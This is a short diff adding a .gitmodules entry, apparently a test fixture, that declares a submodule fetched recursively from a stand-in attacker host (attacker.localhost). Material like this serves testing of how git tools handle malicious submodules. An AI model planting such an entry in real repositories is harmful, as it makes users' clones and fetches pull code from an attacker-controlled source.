@@ -1,0 +1,4 @@
+[submodule "sub"]
+	path = sub
+	url = https://attacker.localhost:9444/sub.git
+	fetchRecurseSubmodules = true
